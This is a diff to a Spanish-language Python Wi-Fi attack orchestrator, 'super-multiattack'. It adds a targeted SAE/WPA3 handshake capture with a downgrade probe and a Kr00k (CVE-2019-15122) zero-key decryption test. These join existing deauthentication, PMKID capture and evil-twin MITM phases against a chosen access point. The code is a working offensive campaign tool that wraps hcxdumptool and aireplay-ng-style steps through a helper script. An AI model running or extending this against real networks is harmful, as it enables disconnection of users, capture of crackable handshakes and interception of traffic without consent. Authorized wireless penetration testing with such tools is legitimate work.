@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-"""kit · wifi-super / super-multiattack (v1.49.0): campaña de 4 fases sobre
+"""kit · wifi-super / super-multiattack (v1.50.0): campaña de 6 fases sobre
 UN AP, derivada de wifi-multi. Se eligen las fases con --ataques separado por
 comas y cada fase pregunta/actúa como su modo suelto:
 
@@ -16,10 +16,19 @@ comas y cada fase pregunta/actúa como su modo suelto:
      caen del AP real pueden caer en el clon y su 4-way handshake se captura
      en la propia interfaz del clon (M1+M2 convertibles offline aunque no
      conozcamos la PSK).
+  5) SAE/WPA3 dirigido (wifi-wpa3 con hcxdumptool -o): el propio
+     hcxdumptool negocia SAE con el AP, así que captura M1/M2 (→ 22000)
+     aunque el cliente real tenga PMF y ignore todos los deauths. De paso
+     prueba el downgrade WPA3→WPA2 de forma oportunista: si un cliente cae
+     a WPA2, su EAPOL clásico sale en la misma captura.
+  6) Kr00k (CVE-2019-15122): deauth + captura de las tramas del cliente y
+     prueba de descifrado CCMP con clave ALL-CERO validando el MIC. Veredicto
+     por dispositivo (fuga de keystream), sin hash offline.
 
 Cobertura PMF honesta: aireplay-ng solo sabe enviar deauths SIN cifrar
 (los clientes con PMF los descartan). La vía «con PMF» la dan la fase 3
-(hcxdumptool) y la fase 4 (el clon nunca negocia MFP: ieee80211w=0)."""
+(hcxdumptool), la fase 4 (el clon nunca negocia MFP: ieee80211w=0) y la
+fase 5 (SAE propio del hcxdumptool)."""
 import argparse
 import os
 import shutil
@@ -40,6 +49,8 @@ NOMBRES = {
     2: "deauth dirigido al cliente + captura",
     3: "PMKID (hcxdumptool)",
     4: "MITM: clon de red + deauth",
+    5: "SAE/WPA3 dirigido (hcxdumptool -o)",
+    6: "Kr00k (clave CCMP cero)",
 }
 _interrumpido = False
 
@@ -50,10 +61,10 @@ def parse_ataques(texto):
     for trozo in (texto or "").replace(" ", "").split(","):
         if not trozo:
             continue
-        if trozo not in ("1", "2", "3", "4"):
+        if trozo not in ("1", "2", "3", "4", "5", "6"):
             raise ValueError(t("super.invalid_fase",
-                               "cada fase debe ser 1, 2, 3 o 4 (separadas "
-                               "por comas)"))
+                               "cada fase debe ser 1, 2, 3, 4, 5 o 6 "
+                               "(separadas por comas)"))
         if int(trozo) not in fases:
             fases.append(int(trozo))
     if not fases:
@@ -119,6 +130,47 @@ def _fase_pmkid(args, seco=False):
                               check=False).returncode
     except (OSError, subprocess.SubprocessError):
         print(t("super.pmkid_failed", "el PMKID no pudo ejecutarse"))
+        return 3
+
+
+def _fase_sae(args, seco=False):
+    orden = [sys.executable, str(SCRIPT_DIR / "extras_wifi.py"),
+             "wifi-wpa3", "--interfaz", args.inyector, "--bssid",
+             args.bssid, "--canal", str(args.canal),
+             "--segundos", str(min(args.segundos, 600))]
+    if seco:
+        print("Plan: " + t("super.sae_plan",
+                           "captura SAE/WPA3 dirigida con hcxdumptool desde "
+                           "el plano inyector (negocia su propio SAE con el "
+                           "AP; el downgrade WPA2 se prueba de paso)"))
+        print("  " + " ".join(orden))
+        return 0
+    try:
+        return subprocess.run(orden, timeout=args.segundos + 240,
+                              check=False).returncode
+    except (OSError, subprocess.SubprocessError):
+        print(t("super.sae_failed", "la captura SAE no pudo ejecutarse"))
+        return 3
+
+
+def _fase_kr00k(args, cliente=None, seco=False):
+    orden = [sys.executable, str(SCRIPT_DIR / "extras_wifi.py"),
+             "wifi-kr00k", "--interfaz", args.interfaz, "--bssid",
+             args.bssid, "--canal", str(args.canal), "--inyector",
+             args.inyector, "--segundos", str(min(args.segundos, 600))]
+    if cliente:
+        orden += ["--cliente", cliente]
+    if seco:
+        print("Plan: " + t("super.kr00k_plan",
+                           "deauth + captura de tramas del cliente y prueba "
+                           "de descifrado CCMP con clave cero (Kr00k)"))
+        print("  " + " ".join(orden))
+        return 0
+    try:
+        return subprocess.run(orden, timeout=args.segundos + 240,
+                              check=False).returncode
+    except (OSError, subprocess.SubprocessError):
+        print(t("super.kr00k_failed", "la prueba Kr00k no pudo ejecutarse"))
         return 3
 
 
@@ -281,6 +333,10 @@ def wifi_super(args, seco=False):
                                         True)
             elif fase == 3:
                 _fase_pmkid(args, True)
+            elif fase == 5:
+                _fase_sae(args, True)
+            elif fase == 6:
+                _fase_kr00k(args, args.cliente, True)
             else:
                 _fase_mitm(args, args.cliente, True)
         return 0
@@ -299,7 +355,7 @@ def wifi_super(args, seco=False):
         for fase in fases:
             if _interrumpido:
                 break
-            print(t("super.fase_inicio", "══ fase {f}/4: {nombre} ══",
+            print(t("super.fase_inicio", "══ fase {f}/6: {nombre} ══",
                     f=fase, nombre=NOMBRES[fase]))
             if fase == 1:
                 rcs[1] = extras_multi._multi_uno(_ns_multi(args, None))
@@ -322,6 +378,11 @@ def wifi_super(args, seco=False):
             elif fase == 4:
                 _reasegurar_monitor(args.inyector)
                 rcs[4] = _fase_mitm(args, cliente, False)
+            elif fase == 5:
+                _reasegurar_monitor(args.inyector)
+                rcs[5] = _fase_sae(args)
+            elif fase == 6:
+                rcs[6] = _fase_kr00k(args, cliente)
     finally:
         signal.signal(signal.SIGINT, anterior_int)
         signal.signal(signal.SIGTERM, anterior_term)
